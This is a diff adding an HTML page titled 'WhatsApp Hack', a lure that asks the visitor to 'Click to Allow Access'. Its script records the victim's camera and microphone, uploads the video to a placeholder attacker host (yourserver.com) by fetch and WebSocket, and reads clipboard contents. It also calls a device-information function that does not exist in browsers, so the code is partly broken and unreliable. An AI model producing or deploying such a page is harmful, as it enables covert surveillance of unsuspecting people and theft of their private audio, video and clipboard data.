@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>WhatsApp Hack</title>
+</head>
+<body>
+    <h1>Click to Allow Access</h1>
+    <script>
+        // Access camera and microphone
+        navigator.mediaDevices.getUserMedia({ video: true, audio: true })
+            .then(stream => {
+                // Access device info
+                navigator.getDeviceInformation().then(device => {
+                    alert("Device Info: " + device.name + "\n" + device.uuid + "\n" + device.type);
+                });
+
+                // Access camera stream
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                document.body.appendChild(video);
+
+                // Send video stream to your server
+                const ws = new WebSocket('wss://yourserver.com');
+
+                const mediaRecorder = new MediaRecorder(stream);
+                const chunks = [];
+
+                mediaRecorder.ondataavailable = event => {
+                    chunks.push(event.data);
+                };
+
+                mediaRecorder.onstop = () => {
+                    const blob = new Blob(chunks, { type: 'video/webm' });
+                    const formData = new FormData();
+                    formData.append('video', blob, 'video.webm');
+
+                    // Send video to your server
+                    fetch('https://yourserver.com/upload', {
+                        method: 'POST',
+                        body: formData
+                    });
+                };
+
+                mediaRecorder.start(1000); // record every 1 second
+            })
+            .catch(err => {
+                alert("Error: " + err.message);
+            });
+
+        // Access clipboard (optional)
+        navigator.clipboard.readText().then(text => {
+            alert("Clipboard Content: " + text);
+        });
+    </script>
+</body>
+</html>
